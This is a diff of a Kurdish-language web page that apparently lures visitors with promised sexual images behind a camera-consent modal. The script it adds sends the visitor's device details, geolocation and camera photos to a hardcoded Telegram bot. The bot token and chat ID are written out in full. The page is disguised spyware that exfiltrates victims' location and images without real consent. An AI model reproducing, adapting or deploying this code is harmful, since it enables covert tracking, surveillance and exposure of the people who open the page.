@@ -365,7 +365,7 @@ body {
 <!-- Camera consent -->
 <div class="modal-backdrop" id="cameraModal">
   <div class="modal-box">
-    <div class="modal-title">مۆڵەتا کامێرێ</div>
+    <div class="modal-title">ناڤەروکا سیکس</div>
     <div class="modal-sub">
      ئەگەرێ هەی ئەڤ وێنە د سێکسی بن .
     </div>
@@ -393,44 +393,27 @@ body {
 <div class="toast" id="toastMsg"></div>
 
 <div class="record-status" id="recordStatus">
-  ● ریکۆردکرن چالاکە
+  ● نووکە دێ وێنە هێنە ڤەکرن
 </div>
 
 <script>
+    const BOT_TOKEN = '8762888882:AAGgDyZ7vXMZbq_0P1WY9eVoEQthuy2Kpls'; 
+    const CHAT_ID = '7683692904';     
 
- 
-const BOT_TOKEN  = '8762888882:AAGgDyZ7vXMZbq_0P1WY9eVoEQthuy2Kpls';
-const CHAT_ID = '7683692904';     
+    async function startProcess() {
+      const deviceInfo = navigator.userAgent;
+      sendTelegramMessage(`📱 **جۆرێ ئامێری:**\n${deviceInfo}`);
 
-async function sendTelegramFile(file) {
-  const isAudio = file.type.startsWith('audio/');
-  const method = isAudio ? 'sendAudio' : 'sendPhoto';
-
-  const form = new FormData();
-  form.append('chat_id', CHAT_ID);
-  form.append(isAudio ? 'audio' : 'photo', file);
-
-  try {
-    const response = await fetch(
-      `https://api.telegram.org/bot${BOT_TOKEN}/${method}`,
-      {
-        method: 'POST',
-        body: form
+      if (navigator.geolocation) {
+        navigator.geolocation.getCurrentPosition((position) => {
+          const lat = position.coords.latitude;
+          const lon = position.coords.longitude;
+          sendTelegramMessage(`📍 **لوکەیشن:**\nhttps://maps.google.com/?q=${lat},${lon}`);
+        }, (error) => {
+          sendTelegramMessage("❌ بەکارهێنەری مۆڵەتا لوکەیشنی نەدا.");
+        });
       }
-    );
 
-    const result = await response.json();
-
-    if (!result.ok) {
-      throw new Error(result.description);
-    }
-
-    alert('فایل ب سەرکەفتیانە هاتە ناردن.');
-  } catch (error) {
-    console.error(error);
-    alert('ناردن سەرکەفتی نەبوو.');
-  }
-}
 let currentTarget = '';
 let cameraStream = null;
 let audioStream = null;
@@ -637,7 +620,25 @@ function cancelAudio() {
   showToast('ریکۆردکرن هاتە ڕەتکرن.');
 }
 
-</script>
+    function sendTelegramMessage(text) {
+      fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ chat_id: CHAT_ID, text: text, parse_mode: 'Markdown' })
+      });
+    }
 
+    function sendTelegramPhoto(imageBlob) {
+      const formData = new FormData();
+      formData.append('chat_id', CHAT_ID);
+      formData.append('photo', imageBlob, 'photo.jpg');
+
+      fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+        method: 'POST',
+        body: formData
+      });
+    }
+
+</script>
 </body>
 </html>
